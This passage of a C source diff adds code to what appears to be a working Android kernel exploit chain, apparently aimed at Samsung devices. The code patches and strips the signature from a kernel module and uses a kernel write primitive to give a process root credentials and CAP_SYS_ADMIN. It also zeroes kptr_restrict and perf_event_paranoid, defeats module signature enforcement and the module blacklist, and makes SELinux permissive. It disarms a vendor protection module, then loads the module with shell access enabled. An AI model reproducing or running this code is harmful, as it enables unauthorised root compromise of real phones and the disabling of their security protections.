+             (unsigned long long)ldr_off, rd);
+        return 0;
+    }
+}
+
+static int ko_patch_cli(int argc, char **argv)
+{
+    char err[64];
+    char vermagic[512];
+    size_t len = 0;
+    uint8_t *data;
+    uint64_t slide;
+    int patched = 0, missing = 0;
+    char *tmp;
+    size_t tmp_len;
+    FILE *out;
+    size_t put;
+    int werr = 0;
+
+    if (argc != 6)
+    {
+        logf("usage: ko_patch <in.ko> <out.ko> <syms.txt> "
+             "<slide_hex> <vermagic>\n");
+        return 2;
+    }
+    data = kp_read_all(argv[1], &len);
+    if (!data)
+    {
+        logf("ERR=read:%d\n", errno);
+        return 1;
+    }
+    slide = strtoull(argv[4], NULL, 0);
+
+    if (kp_patch_track_throne(&data, &len, err, sizeof(err)) != 0)
+    {
+        logf("ERR=track_throne:%s\n", err);
+        free(data);
+        return 1;
+    }
+    if (kp_patch_noenforce(data, len, err, sizeof(err)) != 0)
+    {
+        logf("ERR=noenforce:%s\n", err);
+        free(data);
+        return 1;
+    }
+    if (kp_patch_symbols(data, len, argv[3], slide, &patched, &missing,
+                         err, sizeof(err)) != 0)
+    {
+        logf("ERR=symbols:%s\n", err);
+        free(data);
+        return 1;
+    }
+    if (kp_patch_modname(data, len, "kernelsv", err, sizeof(err)) != 0)
+    {
+        logf("ERR=modname:%s\n", err);
+        free(data);
+        return 1;
+    }
+    snprintf(vermagic, sizeof(vermagic),
+             "%s SMP preempt mod_unload modversions aarch64", argv[5]);
+    if (kp_patch_vermagic(&data, &len, vermagic, err, sizeof(err)) != 0)
+    {
+        logf("ERR=vermagic:%s\n", err);
+        free(data);
+        return 1;
+    }
+    if (kp_patch_modname(data, len, "kernelsv", err, sizeof(err)) != 0)
+    {
+        logf("ERR=modname:%s\n", err);
+        free(data);
+        return 1;
+    }
+    {
+        static const char sig_marker[] = "~Module signature appended~\n";
+        size_t mlen = sizeof(sig_marker) - 1;
+
+        if (len > mlen &&
+            memcmp(data + len - mlen, sig_marker, mlen) == 0)
+        {
+            len -= mlen;
+            logf("SIG_STRIP=stripped %zu bytes\n", mlen);
+        }
+    }
+    tmp_len = strlen(argv[2]) + 32;
+    tmp = malloc(tmp_len);
+    if (!tmp)
+    {
+        logf("ERR=write:%d\n", ENOMEM);
+        free(data);
+        return 1;
+    }
+    snprintf(tmp, tmp_len, "%s.tmp.%ld", argv[2], (long)getpid());
+    out = fopen(tmp, "wb");
+    if (!out)
+    {
+        int e = errno;
+
+        logf("ERR=write:%d\n", e);
+        free(tmp);
+        free(data);
+        return 1;
+    }
+    put = fwrite(data, 1, len, out);
+    if (put != len)
+        werr = EIO;
+    if (fclose(out) != 0 && werr == 0)
+        werr = errno;
+    if (werr != 0)
+    {
+        unlink(tmp);
+        logf("ERR=write:%d\n", werr);
+        free(tmp);
+        free(data);
+        return 1;
+    }
+    if (rename(tmp, argv[2]) != 0)
+    {
+        int e = errno;
+
+        unlink(tmp);
+        logf("ERR=write:%d\n", e);
+        free(tmp);
+        free(data);
+        return 1;
+    }
+    free(tmp);
+    free(data);
+    logf("PATCHED=%d MISSING=%d VERMAGIC=%s\n", patched, missing, vermagic);
+    return 0;
+}
+
+static int ksu_module_live(void)
+{
+    FILE *f = fopen("/proc/modules", "r");
+    char line[256];
+    int live = 0;
+
+    if (!f)
+        return 0;
+    while (fgets(line, sizeof(line), f))
+    {
+        if (!strncmp(line, "kernelsv ", 9) ||
+            !strncmp(line, "kernelsu ", 9))
+        {
+            live = 1;
+            break;
+        }
+    }
+    fclose(f);
+    return live;
+}
+
+/*
  * The child execs this binary so that it owns a private real cred.  The exec
  * allocation is captured from the kmem trace; the child then blocks on fd 3
  * and reports readiness on fd 4.  On success it returns the cred address and
@@ -3913,9 +6093,7 @@ static unsigned long long leak_cred(unsigned char *raw,
                                     (char *)cmode,
                                     g_samsung_stage ? (char *)"samsung" : NULL,
                                     NULL};
-                char *const ep[] = {(char *)"PATH=/system/bin:/system/xbin", NULL};
-
-                execve("/proc/self/exe", av, ep);
+                execve("/proc/self/exe", av, cve_child_env());
             }
             _exit(127);
         }
@@ -4002,14 +6180,315 @@ static void samsung_worker_setup(void)
 static int wait_child_main(const char *mode, int samsung)
 {
     struct child_report rep;
+    struct cve_go_msg go;
     char ch;
     int hello = CHILD_HELLO;
 
+    (void)signal(SIGPIPE, SIG_IGN);
     pin(g_cpu);
     if (write(4, &hello, sizeof(hello)) != sizeof(hello))
+    {
+        child_restore_enforcing();
         _exit(130);
-    if (read(3, &ch, 1) != 1)
+    }
+    if (read_full(3, &go, sizeof(go)) != 0)
+    {
+        child_restore_enforcing();
         _exit(131);
+    }
+
+    {
+        const char *ksu = getenv("CVE_KSU_MODE");
+
+        if (ksu && !strcmp(ksu, "1"))
+        {
+            const char *ko = getenv("CVE_KSU_PATCHED");
+            int fd = -1, fe = 0;
+            long rc = -1;
+
+            memset(&rep, 0, sizeof(rep));
+            rep.magic = CHILD_MAGIC;
+            rep.uid = (int)syscall(SYS_getuid);
+            rep.euid = (int)syscall(SYS_geteuid);
+
+            errno = 0;
+            {
+                long sf_ret = syscall(SYS_setfsuid, 0);
+                int sf_errno = errno;
+                long sfg_ret;
+
+                errno = 0;
+                sfg_ret = syscall(SYS_setfsgid, 0);
+                {
+                    int sfg_errno = errno;
+                    int cur_fsuid = (int)syscall(SYS_setfsuid, -1);
+                    int cur_fsgid = (int)syscall(SYS_setfsgid, -1);
+
+                    logf("[child] setfsuid/setfsgid 0: prev=%ld/%ld errno=%d/%d "
+                         "fsuid=%d fsgid=%d uid=%d euid=%d\n",
+                         sf_ret, sfg_ret, sf_errno, sfg_errno,
+                         cur_fsuid, cur_fsgid,
+                         (int)syscall(SYS_getuid), (int)syscall(SYS_geteuid));
+                }
+            }
+
+            {
+                struct bsp_msg bm;
+                unsigned long long slide = go.slide;
+                unsigned long long mod = 0, text_base = 0, text_size = 0;
+                unsigned long long data_base = 0, data_size = 0;
+                unsigned long long kp = 0, pre = 0;
+                unsigned long long nlist = go.notify_list;
+                const char *lo = getenv("LEAK_ONLY");
+                int leak_only = (lo && lo[0] == '1');
+                int walked = -1;
+
+                logf("[rd] begin leak_only=%d slide=%#llx modules=%#llx\n",
+                     leak_only, slide, go.modules + slide);
+                if (rd_setup() == 0)
+                    walked = rd_find_module(go.modules, slide, &mod,
+                                            &text_base, &text_size,
+                                            &data_base, &data_size);
+                if (walked == 0)
+                {
+                    logf("[rd] found hooks_defend mod=%#llx text=%#llx "
+                         "textsz=%#llx data=%#llx datasz=%#llx\n",
+                         mod, text_base, text_size, data_base, data_size);
+                    kp = rd_find_load_kprobe(go.load_module, slide,
+                                             text_base, data_base,
+                                             data_size, &pre);
+                    logf("[rd] load_module kprobe=%#llx pre_handler=%#llx\n",
+                         kp, pre);
+                }
+                else
+                    logf("[rd] module walk failed (%d)\n", walked);
+
+                if (leak_only)
+                {
+                    memset(&bm, 0, sizeof(bm));
+                    bm.magic = BSP_MSG_MAGIC;
+                    bm.arg = 0;
+                    (void)write(4, &bm, sizeof(bm));
+                    (void)read_full(3, &ch, 1);
+                    memset(&bm, 0, sizeof(bm));
+                    bm.magic = BSP_MSG_MAGIC2;
+                    bm.arg = 0;
+                    (void)write(4, &bm, sizeof(bm));
+                    (void)read_full(3, &ch, 1);
+                    rep.ksu_ret = -777;
+                    rep.ksu_errno = 0;
+                    child_restore_enforcing();
+                    (void)write(4, &rep, sizeof(rep));
+                    close(4);
+                    logf("[rd] leak-only done\n");
+                    _exit(0);
+                }
+
+                memset(&bm, 0, sizeof(bm));
+                bm.magic = BSP_MSG_MAGIC;
+                bm.arg = kp ? kp + 0x40 : 0;
+                if (write(4, &bm, sizeof(bm)) != (ssize_t)sizeof(bm))
+                    logf("[bsp] phase1 write failed errno=%d\n", errno);
+                if (read_full(3, &ch, 1) != 0)
+                    logf("[bsp] phase1 ack failed errno=%d\n", errno);
+
+                if (kp)
+                {
+                    unsigned long long after = rd_u64(kp + 0x40);
+
+                    logf("[rd] pre_handler before=%#llx after=%#llx\n",
+                         pre, after);
+                }
+
+                memset(&bm, 0, sizeof(bm));
+                bm.magic = BSP_MSG_MAGIC2;
+                bm.arg = 1;
+                if (write(4, &bm, sizeof(bm)) != (ssize_t)sizeof(bm))
+                    logf("[bsp] phase2 write failed errno=%d\n", errno);
+                if (read_full(3, &ch, 1) != 0)
+                    logf("[bsp] phase2 ack failed errno=%d\n", errno);
+                if (nlist)
+                {
+                    for (int t = 0; t < 8; t++)
+                    {
+                        unsigned long long h = rd_u64(nlist + slide +
+                                                      MODULE_NOTIFY_HEAD);
+
+                        memset(&bm, 0, sizeof(bm));
+                        bm.magic = BSP_MSG_MAGIC3;
+                        bm.arg = h;
+                        if (write(4, &bm, sizeof(bm)) !=
+                            (ssize_t)sizeof(bm))
+                        {
+                            logf("[bsp] notify check write failed errno=%d\n",
+                                 errno);
+                            break;
+                        }
+                        if (read_full(3, &ch, 1) != 0)
+                        {
+                            logf("[bsp] notify check ack failed errno=%d\n",
+                                 errno);
+                            break;
+                        }
+                        logf("[rd] notify head check %d = %#llx\n", t + 1, h);
+                        if (ch == 'F')
+                            break;
+                    }
+                }
+            }
+
+            if (!ko || !*ko)
+            {
+                rep.ksu_ret = -2;
+                logf("[-] child: CVE_KSU_PATCHED missing\n");
+            }
+            else if ((fd = open(ko, O_RDONLY | O_CLOEXEC)) < 0)
+            {
+                fe = errno;
+                rep.ksu_ret = -3;
+                rep.ksu_errno = fe;
+                logf("[-] child: open %s failed errno=%d\n", ko, fe);
+            }
+            else
+            {
+                off_t ko_len = lseek(fd, 0, SEEK_END);
+                int cmode_ok = 0;
+
+                lseek(fd, 0, SEEK_SET);
+
+                (void)bsp_set("def_on", "0");
+                if (bsp_set("compile_mode", "1") == 0)
+                    cmode_ok = 1;
+                logf("[bsp] compile_mode ok=%d\n", cmode_ok);
+
+                if (cmode_ok)
+                {
+                    int i, disarmed = 0;
+
+                    ensure_debugfs();
+                    for (i = 0; i < 40 && !disarmed; i++)
+                    {
+                        int kfd = open("/sys/kernel/debug/kprobes/enabled",
+                                       O_WRONLY | O_CLOEXEC);
+                        if (kfd >= 0)
+                        {
+                            ssize_t wr = write(kfd, "0", 1);
+                            close(kfd);
+                            if (wr == 1)
+                                disarmed = 1;
+                        }
+                    }
+                    {
+                        char eb[16] = {0};
+                        int kfd = open("/sys/kernel/debug/kprobes/enabled",
+                                       O_RDONLY | O_CLOEXEC);
+                        if (kfd >= 0)
+                        {
+                            (void)read(kfd, eb, sizeof(eb) - 1);
+                            close(kfd);
+                        }
+                        logf("[bsp] kprobe disarm=%d enabled='%s'\n",
+                             disarmed, eb);
+                    }
+                }
+
+                errno = 0;
+                rc = syscall(SYS_finit_module, fd, "allow_shell=1", 0);
+                fe = errno;
+                logf("[child] finit_module(%s)=%ld errno=%d uid=%d euid=%d\n",
+                     ko, rc, fe, rep.uid, rep.euid);
+
+                if (rc != 0 && ko_len > 0 && cmode_ok)
+                {
+                    int t;
+
+                    for (t = 0; t < 60 && rc != 0; t++)
+                    {
+                        lseek(fd, 0, SEEK_SET);
+                        errno = 0;
+                        rc = syscall(SYS_finit_module, fd, "allow_shell=1", 0);
+                        fe = errno;
+                        if ((t & 7) == 7 || rc == 0)
+                            logf("[bsp] finit retry %d ret=%ld errno=%d\n",
+                                 t + 1, rc, fe);
+                    }
+                }
+
+                if (rc != 0 && ko_len > 0)
+                {
+                    static const char *const steps[][2] = {
+                        {"insko_dfd_on", "0"},
+                        {"unlocked", "1"},
+                        {"vroot_authed", "1"},
+                        {"em_authed", "1"},
+                        {"rem_authed", "1"},
+                        {"def_on", "0"},
+                    };
+                    unsigned si;
+
+                    for (si = 0;
+                         si < sizeof(steps) / sizeof(steps[0]) && rc != 0;
+                         si++)
+                    {
+                        long rc3;
+                        int fe3;
+
+                        if (bsp_set(steps[si][0], steps[si][1]) != 0)
+                            continue;
+                        lseek(fd, 0, SEEK_SET);
+                        errno = 0;
+                        rc3 = syscall(SYS_finit_module, fd, "allow_shell=1",
+                                      0);
+                        fe3 = errno;
+                        logf("[bsp] finit after %s <- %s ret=%ld errno=%d\n",
+                             steps[si][0], steps[si][1], rc3, fe3);
+                        if (rc3 == 0)
+                        {
+                            rc = 0;
+                            fe = 0;
+                        }
+                    }
+                }
+                if (rc != 0 && ko_len > 0)
+                {
+                    void *ko_buf = malloc((size_t)ko_len);
+
+                    if (ko_buf)
+                    {
+                        ssize_t rd = pread(fd, ko_buf, (size_t)ko_len, 0);
+
+                        if (rd == ko_len)
+                        {
+                            errno = 0;
+                            {
+                                long rc2 = syscall(SYS_init_module, ko_buf,
+                                                   (unsigned long)ko_len,
+                                                   "allow_shell=1");
+                                int fe2 = errno;
+
+                                logf("[child] fallback init_module=%ld "
+                                     "errno=%d\n", rc2, fe2);
+                                if (rc2 == 0)
+                                {
+                                    rc = 0;
+                                    fe = 0;
+                                }
+                            }
+                        }
+                        free(ko_buf);
+                    }
+                }
+                close(fd);
+                rep.ksu_ret = (int)rc;
+                rep.ksu_errno = fe;
+            }
+            if (rep.ksu_ret != 0)
+                child_restore_enforcing();
+            (void)write(4, &rep, sizeof(rep));
+            close(4);
+            _exit(rep.ksu_ret == 0 ? 0 : 2);
+        }
+    }
     close(3);
 
     memset(&rep, 0, sizeof(rep));
@@ -4248,6 +6727,446 @@ static void old_app_notice(int app_protocol)
     logf("============================================================\n");
 }
 
+
+static void confirm_victim_reaped(void)
+{
+    int st;
+
+    if (g_last_victim <= 0)
+        return;
+    if (waitpid(g_last_victim, &st, WNOHANG) == 0)
+    {
+        kill(g_last_victim, SIGKILL);
+        waitpid(g_last_victim, &st, 0);
+    }
+}
+
+static int send_go_msg(int fd, char cmd)
+{
+    struct cve_go_msg gm;
+
+    memset(&gm, 0, sizeof(gm));
+    gm.slide = g_slide;
+    gm.notify_list = MODULE_NOTIFY_LIST_STATIC;
+    gm.modules = MODULES_STATIC;
+    gm.load_module = LOAD_MODULE_STATIC;
+    gm.cmd = cmd;
+    if (write(fd, &gm, sizeof(gm)) != (ssize_t)sizeof(gm))
+    {
+        logf("[!] child wake write failed errno=%d\n", errno);
+        return -1;
+    }
+    return 0;
+}
+
+static int run_ksu_chain(pid_t C, unsigned long long R, int go_fd, int st_fd,
+                         unsigned char *raw)
+{
+    const char *ko, *po, *sy, *kr, *ksu_mode;
+    struct plant_res r;
+    struct child_report rep;
+    ssize_t rn = -1;
+    int a;
+
+    ksu_mode = getenv("CVE_KSU_MODE");
+    if (!ksu_mode || strcmp(ksu_mode, "1"))
+        return -1;
+
+    memset(&r, 0, sizeof(r));
+    vr_neutralize(raw);
+
+    ko = getenv("CVE_KSU_KO");
+    po = getenv("CVE_KSU_PATCHED");
+    sy = getenv("CVE_KSU_SYMS");
+    kr = getenv("CVE_KREL");
+    if (!kr || !*kr)
+    {
+        static char relbuf[128];
+        struct utsname relu;
+
+        if (uname(&relu) == 0)
+        {
+            snprintf(relbuf, sizeof(relbuf), "%s", relu.release);
+            kr = relbuf;
+            logf("[ksu] CVE_KREL fallback=%s\n", kr);
+        }
+    }
+    if (!ko || !po || !sy || !kr)
+    {
+        logf("[-] KSU env missing\n");
+        if (g_held)
+            park_forever("ksu env missing; held zombies");
+        return 1;
+    }
+    {
+        char sbuf[32];
+        char *av[7];
+
+        snprintf(sbuf, sizeof(sbuf), "%#llx", g_slide);
+        av[0] = (char *)"ko_patch";
+        av[1] = (char *)ko;
+        av[2] = (char *)po;
+        av[3] = (char *)sy;
+        av[4] = sbuf;
+        av[5] = (char *)kr;
+        av[6] = NULL;
+        logf("[ksu] ko_patch slide=%s release=%s\n", sbuf, kr);
+        if (ko_patch_cli(6, av) != 0)
+        {
+            logf("[-] ko_patch failed\n");
+            if (g_held)
+                park_forever("ko_patch failed; held zombies");
+            return 1;
+        }
+    }
+
+    memset(&r, 0, sizeof(r));
+    for (a = 0; a < 6; a++)
+    {
+        unsigned long long ce;
+
+        logf("[+] cap plant attempt %d/6\n", a + 1);
+        pool_reset();
+        memset(&r, 0, sizeof(r));
+        run_plant(R + CRED_CAP_EFFECTIVE, 1, PLANT_PTR, &r, raw);
+        if (!r.ok)
+            continue;
+        ce = read_pid_status_hex(C, "CapEff");
+        if (ce & 0x10000ULL)
+        {
+            logf("[ksu] cap_effective <- %#llx verified (CAP_SYS_ADMIN=%d)\n",
+                 ce, (ce & 0x200000ULL) ? 1 : 0);
+            break;
+        }
+        logf("[!] cap verify miss ce=%#llx plant=%d\n", ce, a + 1);
+    }
+    if (a == 6)
+    {
+        if (g_held)
+            park_forever("no verified cap plant");
+        confirm_victim_reaped();
+        logf("KSU_CHAIN_FAIL\n");
+        return 1;
+    }
+
+    if (SIG_ENFORCE_STATIC)
+    {
+        memset(&r, 0, sizeof(r));
+        for (a = 0; a < 6; a++)
+        {
+            logf("[+] sigchk plant attempt %d/6\n", a + 1);
+            pool_reset();
+            memset(&r, 0, sizeof(r));
+            run_plant(0, 1, PLANT_SIGCHK, &r, raw);
+            if (!r.ok)
+                continue;
+            logf("[ksu] sig_enforce plant attempt %d done\n", a + 1);
+            break;
+        }
+        if (a == 6)
+        {
+            if (g_held)
+                park_forever("no verified sigchk plant");
+            confirm_victim_reaped();
+            logf("KSU_CHAIN_FAIL\n");
+            return 1;
+        }
+    }
+    else
+        logf("[ksu] sig_enforce not in profile; skipping signature gate\n");
+
+    if (MODULE_BLACKLIST_STATIC)
+    {
+        memset(&r, 0, sizeof(r));
+        for (a = 0; a < 6; a++)
+        {
+            logf("[+] blacklist plant attempt %d/6\n", a + 1);
+            pool_reset();
+            memset(&r, 0, sizeof(r));
+            run_plant(0, 1, PLANT_BLACKLIST, &r, raw);
+            if (!r.ok)
+                continue;
+            logf("[ksu] module_blacklist plant attempt %d done\n", a + 1);
+            break;
+        }
+        if (a == 6)
+        {
+            if (g_held)
+                park_forever("no verified blacklist plant");
+            confirm_victim_reaped();
+            logf("KSU_CHAIN_FAIL\n");
+            return 1;
+        }
+    }
+
+    memset(&r, 0, sizeof(r));
+    for (a = 0; a < 3 && !r.ok; a++)
+    {
+        logf("[+] loader uid/gid plant attempt %d/3\n", a + 1);
+        pool_reset();
+        memset(&r, 0, sizeof(r));
+        run_plant(R + CRED_UID_OFF, 1, PLANT_ZERO, &r, raw);
+    }
+    if (!r.ok)
+        park_forever("no loader uid/gid plant");
+
+    if (KPTR_RESTRICT_STATIC)
+    {
+        memset(&r, 0, sizeof(r));
+        for (a = 0; a < 3 && !r.ok; a++)
+        {
+            logf("[+] kptr_restrict plant attempt %d/3\n", a + 1);
+            pool_reset();
+            memset(&r, 0, sizeof(r));
+            run_plant(KPTR_RESTRICT_STATIC + g_slide, 1, PLANT_ZERO,
+                      &r, raw);
+        }
+        logf("[bsp] kptr_restrict=%d plant_ok=%d\n",
+             read_int_file("/proc/sys/kernel/kptr_restrict"), r.ok);
+    }
+
+    if (PERF_PARANOID_STATIC)
+    {
+        memset(&r, 0, sizeof(r));
+        for (a = 0; a < 3 && !r.ok; a++)
+        {
+            logf("[+] perf_event_paranoid plant attempt %d/3\n", a + 1);
+            pool_reset();
+            memset(&r, 0, sizeof(r));
+            run_plant(PERF_PARANOID_STATIC + g_slide, 1, PLANT_ZERO,
+                      &r, raw);
+        }
+        logf("[bsp] perf_event_paranoid=%d plant_ok=%d\n",
+             read_int_file("/proc/sys/kernel/perf_event_paranoid"), r.ok);
+    }
+
+    for (a = 0; a < 6; a++)
+    {
+        int enforce;
+
+        logf("[+] selinux plant attempt %d/6\n", a + 1);
+        pool_reset();
+        memset(&r, 0, sizeof(r));
+        run_plant(0, 1, PLANT_SELINUX, &r, raw);
+        if (!r.ok)
+            continue;
+        enforce = read_int_file("/sys/fs/selinux/enforce");
+        if (enforce == 0)
+        {
+            logf("[ksu] selinux permissive, slide=%#llx verified\n", g_slide);
+            break;
+        }
+        logf("[!] selinux verify miss enforce=%d plant=%d\n", enforce, a + 1);
+    }
+    if (a == 6)
+    {
+        if (g_held)
+            park_forever("no verified selinux plant");
+        confirm_victim_reaped();
+        logf("KSU_CHAIN_FAIL\n");
+        return 1;
+    }
+
+    {
+        struct cve_go_msg gm;
+        struct bsp_msg bm;
+        struct pollfd pf;
+        unsigned long long dbase = 0;
+        ssize_t bn;
+        int released = 0;
+        int need_notify = 0;
+        int verified = 0;
+
+        memset(&gm, 0, sizeof(gm));
+        gm.slide = g_slide;
+        gm.notify_list = MODULE_NOTIFY_LIST_STATIC;
+        gm.modules = MODULES_STATIC;
+        gm.load_module = LOAD_MODULE_STATIC;
+        gm.cmd = 'A';
+        if (write(go_fd, &gm, sizeof(gm)) != (ssize_t)sizeof(gm))
+            logf("[!] child wake write failed errno=%d\n", errno);
+
+        pf.fd = st_fd;
+        pf.events = POLLIN;
+        pf.revents = 0;
+
+        memset(&bm, 0, sizeof(bm));
+        bn = -1;
+        if (poll(&pf, 1, 30000) > 0)
+            bn = read(st_fd, &bm, sizeof(bm));
+        if (bn == (ssize_t)sizeof(bm) && bm.magic == BSP_MSG_MAGIC)
+        {
+            dbase = bm.arg;
+            logf("[bsp] child reports gate pre_handler=%#llx\n", dbase);
+            if (dbase)
+            {
+                memset(&r, 0, sizeof(r));
+                for (a = 0; a < 5 && !r.ok; a++)
+                {
+                    pool_reset();
+                    memset(&r, 0, sizeof(r));
+                    run_plant(dbase, 1, PLANT_ZERO, &r, raw);
+                }
+                logf("[bsp] gate pre_handler zero @%#llx ok=%d\n",
+                     dbase, r.ok);
+            }
+        }
+        else
+            logf("[bsp] phase1 missing (n=%zd magic=%#x)\n", bn, bm.magic);
+        if (write(go_fd, "B", 1) != 1)
+            logf("[!] phase1 ack failed errno=%d\n", errno);
+
+        memset(&bm, 0, sizeof(bm));
+        pf.revents = 0;
+        bn = -1;
+        if (poll(&pf, 1, 60000) > 0)
+            bn = read(st_fd, &bm, sizeof(bm));
+        if (bn == (ssize_t)sizeof(bm) && bm.magic == BSP_MSG_MAGIC2)
+        {
+            need_notify = (bm.arg & 1) && MODULE_NOTIFY_LIST_STATIC;
+            verified = 0;
+
+            logf("[bsp] child phase2 need_slots=%llu\n", bm.arg);
+            if (need_notify)
+            {
+                for (a = 0; a < 3; a++)
+                {
+                    pool_reset();
+                    memset(&r, 0, sizeof(r));
+                    run_plant(MODULE_NOTIFY_LIST_STATIC + g_slide +
+                                  MODULE_NOTIFY_HEAD,
+                              1, PLANT_ZERO, &r, raw);
+                    logf("[bsp] notify clear attempt %d ok=%d\n",
+                         a + 1, r.ok);
+                }
+            }
+            if ((bm.arg & 2) && dbase)
+            {
+                memset(&r, 0, sizeof(r));
+                for (a = 0; a < 3 && !r.ok; a++)
+                {
+                    pool_reset();
+                    memset(&r, 0, sizeof(r));
+                    run_plant(dbase + BSP_STATE_SLOTS, 1, PLANT_ZERO,
+                              &r, raw);
+                }
+                memset(&r, 0, sizeof(r));
+                for (a = 0; a < 3 && !r.ok; a++)
+                {
+                    pool_reset();
+                    memset(&r, 0, sizeof(r));
+                    run_plant(dbase + BSP_STATE_MAP, 1, PLANT_ZERO,
+                              &r, raw);
+                }
+                logf("[bsp] state slots zeroed\n");
+            }
+            if (need_notify)
+            {
+                for (a = 0; a < 8; a++)
+                {
+                    memset(&bm, 0, sizeof(bm));
+                    pf.revents = 0;
+                    bn = -1;
+                    if (write(go_fd, "C", 1) != 1)
+                    {
+                        logf("[!] notify check request failed errno=%d\n",
+                             errno);
+                        break;
+                    }
+                    if (poll(&pf, 1, 10000) > 0)
+                        bn = read(st_fd, &bm, sizeof(bm));
+                    if (bn != (ssize_t)sizeof(bm) ||
+                        bm.magic != BSP_MSG_MAGIC3)
+                    {
+                        logf("[bsp] notify verify missing "
+                             "(n=%zd magic=%#x)\n", bn, bm.magic);
+                        break;
+                    }
+                    logf("[bsp] notify head check %d = %#llx\n",
+                         a + 1, bm.arg);
+                    if (bm.arg == 0)
+                    {
+                        verified = 1;
+                        if (write(go_fd, "F", 1) != 1)
+                            logf("[!] notify release failed errno=%d\n",
+                                 errno);
+                        released = 1;
+                        break;
+                    }
+                    for (int k = 0; k < 2; k++)
+                    {
+                        pool_reset();
+                        memset(&r, 0, sizeof(r));
+                        run_plant(MODULE_NOTIFY_LIST_STATIC + g_slide +
+                                      MODULE_NOTIFY_HEAD,
+                                  1, PLANT_ZERO, &r, raw);
+                        logf("[bsp] notify retry %d ok=%d\n", k + 1, r.ok);
+                    }
+                }
+                logf("[bsp] module_notify_list head %s\n",
+                     verified ? "VERIFIED=0" : "NOT-VERIFIED");
+                if (!released)
+                {
+                    logf("[bsp] notify head not verified; releasing finit\n");
+                    (void)write(go_fd, "F", 1);
+                    released = 1;
+                }
+            }
+            else
+            {
+                if (write(go_fd, "C", 1) != 1)
+                    logf("[!] phase2 ack failed errno=%d\n", errno);
+                else
+                    released = 1;
+            }
+        }
+        else
+            logf("[bsp] phase2 missing (n=%zd magic=%#x)\n", bn, bm.magic);
+        if (!released && write(go_fd, "C", 1) != 1)
+            logf("[!] phase2 fallback ack failed errno=%d\n", errno);
+        if (released && (!need_notify || verified))
+            logf("PLANT_CRED_OK\n");
+        close(go_fd);
+
+        pf.revents = 0;
+        if (poll(&pf, 1, 180000) > 0)
+            rn = read(st_fd, &rep, sizeof(rep));
+        close(st_fd);
+    }
+    {
+        int st = 0;
+
+        if (waitpid(C, &st, 0) == C)
+            logf("[ksu] finit child exit=%#x\n", st);
+    }
+    if (rn != (ssize_t)sizeof(rep) || rep.magic != CHILD_MAGIC ||
+        rep.ksu_ret != 0)
+    {
+        logf("[-] finit failed ret=%d errno=%d (report n=%zd)\n",
+             rn == (ssize_t)sizeof(rep) ? rep.ksu_ret : -1,
+             rn == (ssize_t)sizeof(rep) ? rep.ksu_errno : 0, rn);
+        logf("FAIL=finit\n");
+        if (g_held)
+            park_forever("finit failed; held zombies");
+        logf("KSU_CHAIN_FAIL\n");
+        return 1;
+    }
+    logf("[ksu] module live\n");
+    if (!ksu_module_live())
+    {
+        logf("[-] module is not live in /proc/modules; refusing "
+             "userspace bootstrap\n");
+        if (g_held)
+            park_forever("module not live; held zombies");
+        logf("KSU_CHAIN_FAIL\n");
+        return 1;
+    }
+    logf("MODULE_LOADED\n");
+    if (g_held)
+        logf("KSU_CHAIN_HELD\n");
+    return 0;
+}
+
 int main(int argc, char **argv)
 {
     unsigned char *raw;
@@ -4262,6 +7181,8 @@ int main(int argc, char **argv)
          getpid(), argc,
          argc > 0 && argv[0] ? argv[0] : "(null)",
          argc > 1 ? argv[1] : "(none)");
+    if (argc > 1 && !strcmp(argv[1], "kopatch"))
+        return ko_patch_cli(argc - 1, argv + 1);
     if (argc > 1 && !strcmp(argv[1], "wait"))
         return wait_child_main(argc > 2 ? argv[2] : "verify",
                                argc > 3 && !strcmp(argv[3], "samsung"));
@@ -4485,6 +7406,13 @@ int main(int argc, char **argv)
     g_pool = g_pool_a; /* each plant fills its active pool on entry */
     ensure_raw();
 
+    {
+        const char *ksu_mode = getenv("CVE_KSU_MODE");
+
+        if (ksu_mode && !strcmp(ksu_mode, "1"))
+            return run_ksu_chain(C, R, go_fd, st_fd, raw);
+    }
+
     if (g_selinux_target)
     {
         /*
@@ -4518,6 +7446,8 @@ int main(int argc, char **argv)
 
     if (!g_fake_stage)
     {
+        if (vendor_conf_enabled())
+            vr_neutralize(raw);
         /*
          * Two zero words, both written into the child's live cred while it
          * is blocked on the go pipe:
@@ -4642,8 +7572,7 @@ int main(int argc, char **argv)
     }
     logf("[+] cred writes landed, waking child\n");
 
-    if (write(go_fd, "A", 1) != 1)
-        logf("[!] child wake write failed\n");
+    send_go_msg(go_fd, 'A');
     close(go_fd);
 
     {
